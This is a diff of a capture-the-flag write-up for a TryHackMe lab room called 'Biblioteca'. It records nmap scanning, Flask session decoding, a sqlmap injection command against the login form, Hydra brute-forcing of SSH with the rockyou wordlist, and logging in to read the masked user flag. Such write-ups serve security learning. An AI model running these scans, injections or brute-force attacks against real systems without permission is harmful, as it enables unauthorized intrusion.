@@ -1,12 +1,12 @@
 # Biblioteca
 
 This CTF room provides a target Lab Machine & AttackBox machine and asks "what is the user flag & root flag?" 
-
 Used -p- "all ports" param for CTF context purposes only (otherwise, it's too noisy).    
 
 
 #### Q: What is the user flag?
-A: 
+A: THM{G0O************************************}
+
 
 ```bash 
 nmap -sC -sV -vvv -p- -oN bibliotec.nmap 10.66.152.33
@@ -156,7 +156,7 @@ session {
 ```
 Used CyberChef > Flask Session Decode on the session value: 
 ```bash
-eyJpZCI6MSwibG9nZ2VkaW4iOnRydWUsInVzZXJuYW1lIjoic21va2V5In0.axEAIw.WMYF-tYGo8Vw_mMQ3HRbIbiuoAI"
+eyJpZCI6MSwibG9nZ2VkaW4iOnRydWUsInVzZXJuYW1lIjoic21va2V5In0.axEAIw.WMYF-tYGo8Vw_mMQ3HRbIbiuoAI
 {
     "id": 1,
     "loggedin": true,
@@ -268,13 +268,45 @@ Since, user.txt (the likely location of the User flag) is under hazel's folder a
 
 ```bash 
 sqlmap -u 'http://10.66.151.191:8000/login' --data='username=hazel&password=x' -p username --batch -D website --search -C user,pass
-
-
-
 ```
 
+Next I searched around and found a way to brute force hazel's SSH credentials with Hydra, from AttackBox: 
+```bash 
+hydra -l hazel -P /usr/share/wordlists/rockyou.txt 10.66.132.234 ssh
+#...
+[DATA] attacking ssh://10.66.132.234:22/
+[STATUS] 151.00 tries/min, 151 tries in 00:01h, 14344248 to do in 1583:16h, 15 active
+#...
+[22][ssh] host: 10.66.132.234   login: hazel   password: *******
+1 of 1 target successfully completed, 1 valid password found
+#...
+```
 
+Now back to connecting via SSH on port 22 using the password provided by Hydra:
+```bash 
+ssh hazel@10.66.132.234
+#...
+hazel@ip-10-66-132-234:~$ id
+uid=1001(hazel) gid=1001(hazel) groups=1001(hazel)
+hazel@ip-10-66-132-234:~$ pwd
+/home/hazel
+hazel@ip-10-66-132-234:~$ ls -la
+total 32
+drwxr-xr-x 3 root  root  4096 Mar  2  2022 .
+drwxr-xr-x 5 root  root  4096 Dec  4 06:24 ..
+lrwxrwxrwx 1 root  root     9 s Dec  7  2021 .bash_history -> /dev/null
+-rw-r--r-- 1 hazel hazel  220 Feb 25  2020 .bash_logout
+-rw-r--r-- 1 hazel hazel 3771 Feb 25  2020 .bashrc
+drwx------ 2 hazel hazel 4096 Dec  7  2021 .cache
+-rw-r----- 1 root  hazel  497 Dec  7  2021 hasher.py
+-rw-r--r-- 1 hazel hazel  807 Feb 25  2020 .profile
+-rw-r----- 1 root  hazel   45 Mar  2  2022 user.txt
+-rw------- 1 hazel hazel    0 Dec  7  2021 .viminfo
+hazel@ip-10-66-132-234:~$ cat user.txt
 
+THM{G0O************************************}
+```
+<br />
 
 
 #### Q: What is the root flag?
